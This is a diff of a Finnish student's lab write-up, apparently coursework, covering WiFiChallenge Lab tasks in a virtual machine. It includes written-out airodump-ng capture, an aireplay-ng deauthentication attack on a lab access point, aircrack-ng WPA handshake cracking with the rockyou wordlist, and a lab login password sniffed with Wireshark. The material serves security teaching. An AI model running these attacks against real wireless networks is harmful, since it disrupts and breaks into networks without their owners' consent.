@@ -100,6 +100,22 @@ Komennon rakenne:
 Onnistunut kysely! Vastaus on _wifi-free_.
 
 ### 05. What is the flag in the hidden AP router behind default credentials? 
+Yritin alunperin tehtävässä päästä käsiksi managed-rajapintojen kautta verkkoon, käyttäen wlan0 rajapintaa, mutta laitteisto kiukutteli väittäen ettei tätä ole. Yritin samaa uudelleen wlan1 ja wlan2 rajapinnoissa, mutta en saanut minkäänlaisia tuloksia joten luovutin ja siirryin läpikävelyn pariin. Tämä suositteli luomaan _free.conf_- tiedoston ja antamaan tälle sisällöksi:
+```
+network={
+	ssid="$ESSID"
+	key_mgmt=NONE
+	scan_ssid=1
+}
+```
+
+Tämän jälkeen annamme terminaalissa komennon ```wpa_supplicant -Dnl80211 -iwlan2 -c free.conf``` ja avaamme uuden terminaalin jolle annamme root-oikeudet ja komennon ```dhclient wlan2 -v```. Tämän PITÄISI antaa meille IP osoitteen 192.168.16.1, mutta itse en saanut mitään...
+
+<img width="741" height="425" alt="VirtualBox_WiFiChallenge Lab v2 5 1_29_11_2026_23_43_49" src="https://github.com/user-attachments/assets/f05d84ef-d5f2-43cb-8e0a-7dfbd1f3f4dc" />
+
+Tehtävä tuntui olevan hieman kirottu ja toimimaton...
+### 6. What is the flag on the AP router of the wifi-guest network?
+
 Löydämme helposti aiemmasta kaappauksestamme _wifi-quest_ verkon.
 
 <img width="872" height="555" alt="VirtualBox_WiFiChallenge Lab v2 5 1_29_11_2026_22_57_15" src="https://github.com/user-attachments/assets/b9bbcd43-09b8-4a22-8dd2-6503c1151b32" />
@@ -121,8 +137,47 @@ Näemmekin paljon kutsuja osoitteeseen _192.168.10.1_. Kokeillaan avata tämä v
 
 <img width="891" height="712" alt="VirtualBox_WiFiChallenge Lab v2 5 1_29_11_2026_23_25_16" src="https://github.com/user-attachments/assets/abff5eaa-2adc-41f3-97ac-aa5d71964f82" />
 
-Hmmm, osoitteemme ei näytä toimivan.
+Hmmm, osoitteemme ei näytä toimivan... Wireshark näyttää kirjautumissivuston käyttäjänimeksi _"free1"_ ja salasanaksi _"Jylliq8UajZlfEK"_.
+
+### 08. What is the wifi-mobile AP password?
+Kaapataan jälleen näkyvät verkot komennolla:
+
+```
+airodump-ng wlan0mon
+```
+
+<img width="794" height="476" alt="VirtualBox_WiFiChallenge Lab v2 5 1_30_11_2026_00_35_27" src="https://github.com/user-attachments/assets/dba6ad85-d31e-4a9c-aaba-017ccb5143a8" />
+
+Haluamamme _wifi_mobile_-verkko löytyy kanavalta 6. Suodatetaan liikennettä luentomateriaaleista löytyvällä komennolla:
+
+```
+airodump-ng -w wpa-psk wlan0mon -c 6
+```
+
+<img width="809" height="509" alt="VirtualBox_WiFiChallenge Lab v2 5 1_30_11_2026_00_38_08" src="https://github.com/user-attachments/assets/991233e4-9a54-4bf0-be71-dc3f4da3afca" />
+
+Avataan toinen terminaali joka deauthentikoi edellisellä komennolla löydyttyä wifi-mobilen BSSID:tä.
+
+```
+sudo aireplay-ng -0 10 -a F0:9F:C2:71:22:12 wlan0mon
+```
+<img width="713" height="375" alt="VirtualBox_WiFiChallenge Lab v2 5 1_30_11_2026_00_38_32" src="https://github.com/user-attachments/assets/adf6c7d5-8271-487c-8481-6b220db7b858" />
+
+Käyttämällä aiemmin lataamiamme rockyou-salasanojamme lähdetään murtamaan kaappaustietojamme. 
+
+```
+aircrack-ng wpa-psk-01.cap -w rockyou.txt
+```
+
+<img width="728" height="474" alt="VirtualBox_WiFiChallenge Lab v2 5 1_30_11_2026_00_39_29" src="https://github.com/user-attachments/assets/7573d9a0-f1ea-47fe-bced-875ed69a8840" />
+
+Ja näin on salasanamme murrettu!
+## b) Kirjoita raportti siitä mitä opit ja mitkä asia yllättivät sinut kun tutustuit harjoitukseen.
+
+## c) Miten suhtautumisesi WLanin turvallisuuteen muuttui sen jälkeen kun teit harjoitukset?
 ## Lähteet:
 Karvinen 2026: Verkkoon tunkeutuminen ja tiedustelu. Luettavissa: https://terokarvinen.com/verkkoon-tunkeutuminen-ja-tiedustelu/ Luettu 29.11.2026
+
+r4ulcl 2023: Walkthrough WiFiChallenge Lab v2.0 Luettavissa: https://r4ulcl.com/posts/walkthrough-wifichallenge-lab-2.0/ Luettu 29.11.2026
 
 WiFi Challenge Lab: Challenges. Luettavissa: https://lab.wifichallenge.com/challenges Luettu 29.11.2026
